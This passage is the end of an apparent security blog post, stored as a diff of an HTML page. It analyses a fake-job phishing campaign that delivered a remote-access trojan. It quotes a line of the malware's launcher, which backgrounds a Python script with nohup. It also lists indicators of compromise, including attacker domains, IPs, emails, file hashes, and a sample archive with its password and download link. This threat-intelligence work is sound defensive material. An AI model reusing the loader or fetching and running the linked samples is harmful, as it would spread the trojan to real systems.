+</span></span><span class="line"><span class="cl">nohup <span class="s2">&#34;</span><span class="nv">$PYTHON</span><span class="s2">&#34;</span> <span class="s2">&#34;</span><span class="nv">$TMP_PY_SCRIPT</span><span class="s2">&#34;</span> &gt; nohup.out 2&gt;<span class="p">&amp;</span><span class="m">1</span> <span class="p">&amp;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>This was essentially the same RAT as before, <a class="link" href="#analysis-of-the-malicious-script" >with the same mechanisms already explained</a>, which would run again on the victim&rsquo;s system.</p>
+<h2 id="final-word"><strong><strong>Final word</strong></strong>
+</h2><hr>
+<p>Perhaps the key takeaway from this incident should serve as a direct warning: be vigilant, because this model of social engineering, especially through fake job offers, is proliferating at an alarming rate. </p>
+<p>While these methods may not always be the work of nation-state actors, there is a vast community of cybercriminals who are actively adopting these new techniques to deceive people. </p>
+<p>They creatively use everything from trojanized test projects to phishing scams to exploit the trust and ambition of professionals. Therefore, maintaining a healthy skepticism towards any unsolicited offer is no longer just advice, but an essential defense against this widespread and evolving threat.</p>
+<h2 id="iocs"><strong><strong>IOCs</strong></strong>
+</h2><hr>
+<ul>
+<li><strong>VPN Server:</strong> 5.223.53[.]161</li>
+<li><strong>Domains:</strong>
+<ul>
+<li>netupdates[.]info → 45.61.139[.]22</li>
+<li>searchbox[.]info → 162.33.177[.]48</li>
+<li>withharry[.]pro → 162.33.177[.]47</li>
+<li>meet.google.join-uk[.]com → 144.172.103[.]23</li>
+</ul>
+</li>
+<li><strong>Emails:</strong>
+<ul>
+<li>harryking940610[@]gmail[.]com</li>
+<li>nicholasharper000[@]gmail[.]com</li>
+</ul>
+</li>
+<li><strong>Files:</strong>
+<ul>
+<li>Chartflow_analysis_deploy.zip → sha1: ee0d6cc029f90a7a0b18c8c9980c906d3cef5cbb</li>
+<li>audio_driver_installer.sh → sha1: 5de93beec432a5271deca2a91343bd669cc553e8</li>
+<li>password: as2025</li>
+<li><a class="link" href="https://github.com/Miladbr/Threat-Intel-Writeups/tree/main/Operation-Fake-Job"  target="_blank" rel="noopener"
+    >Download</a> </li>
+</ul>
+</li>
+<li><strong>Accounts:</strong>
+<ul>
+<li>Twitter: <a class="link" href="https://x.com/HarryK1ng62657"  target="_blank" rel="noopener"
+    >https://x.com/HarryK1ng62657</a></li>
+<li>Twitter: <a class="link" href="https://x.com/HarperNich46559/"  target="_blank" rel="noopener"
+    >https://x.com/HarperNich46559/</a></li>
+<li>GitHub: <a class="link" href="https://github.com/HarryKingWork"  target="_blank" rel="noopener"
+    >https://github.com/HarryKingWork</a></li>
+</ul>
+</li>
+</ul>
+
+</section>
+
+
+    <footer class="article-meta article-footer">
+    
+    <section class="article-tags">
+        
+            <a href="/tags/malware/">Malware</a>
+        
+            <a href="/tags/phishing/">Phishing</a>
+        
+            <a href="/tags/threat_intelligence/">Threat_intelligence</a>
+        
+    </section>
+
+
+    </footer>
+
+
+    
+</article>
+
+    
+
+    
+
+     
+    
+        
+
+
+    
+
+    <footer class="site-footer">
+    <section class="copyright">
+        &copy; 
+        
+        2026 Milad&#39;s blog
+    </section>
+    
+    <section class="powerby">
+        Built with <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> <br />
+        Theme <b><a href="https://github.com/CaiJimmy/hugo-theme-stack" target="_blank" rel="noopener" data-version="4.0.3">Stack</a></b> designed by <a href="https://jimmycai.com" target="_blank" rel="noopener">Jimmy</a>
+    </section>
+</footer>
+
+
+    
+
+
+
+<script type="module">
+    import gallery from '\/ts\/gallery.js';
+
+    const articleContent = document.querySelector('.article-content');
+    const shouldLoad = articleContent && (articleContent.querySelectorAll('figure').length > 0 || articleContent.querySelectorAll('img.gallery-image').length > 0);
+    
+    if (shouldLoad) {
+        gallery(articleContent);
+
+        const PhotoSwipeLightbox = (await import("https:\/\/cdn.jsdelivr.net\/npm\/photoswipe@5.4.4\/dist\/photoswipe-lightbox.esm.min.js")).default;
+        const styleHref = "https:\/\/cdn.jsdelivr.net\/npm\/photoswipe@5.4.4\/dist\/photoswipe.css";
+
+        const styleTag = document.createElement('link');
+        styleTag.rel = 'stylesheet';
+        styleTag.href = styleHref;
+        document.head.appendChild(styleTag);
+
+        const lightbox = new PhotoSwipeLightbox({
+            gallerySelector: '.article-content',
+            childSelector: 'figure a.image-link',
+            pswpModule: () => import("https:\/\/cdn.jsdelivr.net\/npm\/photoswipe@5.4.4\/dist\/photoswipe.esm.min.js")
+        });
+        lightbox.init();
+    }
+</script>
+
+    
+
+            </main>
+        </div>
+        
+<script type="text/javascript" src="/ts/main.ab01c214af774e02e9ce5e388c6cf10410c4e08a93d363d9f5ec23d7810a2524.js" defer></script>
+
+
+    </body>
+</html>
